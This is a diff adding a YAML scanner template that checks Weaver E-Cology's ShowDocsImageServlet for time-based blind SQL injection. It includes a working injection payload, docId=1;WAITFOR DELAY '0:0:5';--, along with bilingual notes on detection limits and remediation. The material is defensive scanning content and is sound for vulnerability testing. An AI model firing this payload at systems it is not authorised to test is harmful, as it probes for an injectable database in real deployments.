@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0501
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /weaver/weaver.docs.docs.ShowDocsImageServlet?docId=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：docId 提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /weaver/weaver.docs.docs.ShowDocsImageServlet?docId=$payload
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：docId 拼接 WAITFOR 延时（仅延时探测）
+    ExecuteCondition: ""
+    Payloads:
+      - 1;WAITFOR DELAY '0:0:5';--
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微 E-Cology ShowDocsImageServlet SQL注入（时间盲注）
+    Description: |-
+      泛微 E-Cology 的 /weaver/weaver.docs.docs.ShowDocsImageServlet 文档图片接口未鉴权，
+      docId 参数直接拼进 SQL（MSSQL）。
+      （**基线时间盲注**）：第 1 步基线 docId=1；第 2 步 docId=1;WAITFOR DELAY '0:0:5';--；
+      注入步耗时 ≥ 基线 + 4000ms 即判定。
+      已知边界：后端为 Oracle 时 WAITFOR 无效（漏报）；图片接口对非法 docId 直接报错也可能造成漏报；
+      只做延时探测。
+    Solution: 升级泛微 E-Cology 到官方修复版本；docId 强制整型；servlet 增加鉴权。
+    AffectedProducts: 泛微 e-cology（文档组件 ShowDocsImageServlet）
+  en:
+    Name: Weaver E-Cology ShowDocsImageServlet SQL Injection (time-based blind)
+    Description: |-
+      The /weaver/weaver.docs.docs.ShowDocsImageServlet document-image endpoint of Weaver E-Cology
+      is unauthenticated with the docId parameter concatenated into SQL (MSSQL).
+      Judgment basis (**baseline time-based blind**): step 1 baseline docId=1; step 2
+      docId=1;WAITFOR DELAY '0:0:5';--; the injected step taking ≥ baseline + 4000 ms confirms it.
+      Known limitations: Oracle backends ignore WAITFOR (miss); the image endpoint erroring on invalid docId may
+      also miss; delay probing only.
+    Solution: Upgrade Weaver E-Cology to the official fixed version; cast docId to integer; add authentication to the servlet.
+    AffectedProducts: Weaver e-cology (document component ShowDocsImageServlet)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
